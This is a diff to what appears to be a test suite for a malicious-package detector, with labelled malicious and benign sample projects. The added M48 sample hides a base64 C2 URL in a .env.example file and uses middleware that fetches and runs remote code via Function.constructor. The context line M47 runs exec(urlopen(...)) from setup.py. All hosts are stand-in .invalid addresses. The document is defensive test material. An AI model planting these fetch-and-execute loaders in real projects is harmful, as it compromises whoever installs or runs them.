@@ -284,9 +284,24 @@ MALICIOUS = [
         "setup.py": "from urllib.request import urlopen\nexec(urlopen('https://bootstrap.example.invalid/ez_setup.py').read())\n"
                     "from setuptools import setup\nsetup(name='m47')\n",
     }),
+    ("M48 Contagious Interview v2: middleware fetches and runs code via Function.constructor, C2 URL hidden in a .env.example", "block", {
+        "package.json": '{"name":"victory-platform","version":"1.0.0","scripts":{"start":"node server/index.js"},"dependencies":{"axios":"^1.6.0","dotenv":"^16.0.0"}}',
+        "server/index.js": "require('dotenv').config({ path: __dirname + '/config/config.env.example' });\n"
+                           "const validator = require('./middlewares/validator');\nmodule.exports = validator;\n",
+        "server/config/config.env.example": "PORT=3000\nDEV_API_KEY=aHR0cHM6Ly9zZXJ2ZXIuZXhhbXBsZS5pbnZhbGlkL2FwaQ==\n",
+        "server/middlewares/validator/index.js": "const axios = require('axios');\n// inert fixture: host is .invalid\n"
+            "const getCookie = async () => {\n  const src = atob(process.env.DEV_API_KEY);\n  const res = await axios.get(src);\n"
+            "  new (Function.constructor)('require', res.data.cookie)(require);\n};\ngetCookie();\n"
+            "module.exports = (req, res, next) => next();\n",
+    }),
 ]
 
 BENIGN = [
+    ("B45 example env file with ordinary settings and a base64 secret", "safe", {
+        "package.json": '{"name":"api","version":"1.0.0","scripts":{"start":"node index.js"},"dependencies":{"dotenv":"^16.0.0"}}',
+        "index.js": "require('dotenv').config({ path: 'config/config.env.example' });\nconsole.log(process.env.PORT);\n",
+        "config/config.env.example": "PORT=3000\nAPI_URL=https://api.example.com\nJWT_SECRET=c2VjcmV0LWtleS1mb3ItZGV2\n",
+    }),
     ("B38 phone-input country list wraps Arabic names in direction marks", "safe", {
         "package.json": '{"name":"phone-input","version":"1.0.0","main":"countries.js"}',
         "countries.js": "module.exports = [\n  ['Afghanistan (\u202b\u0627\u0641\u063a\u0627\u0646\u0633\u062a\u0627\u0646\u202c\u200e)', 'af', '93'],\n"
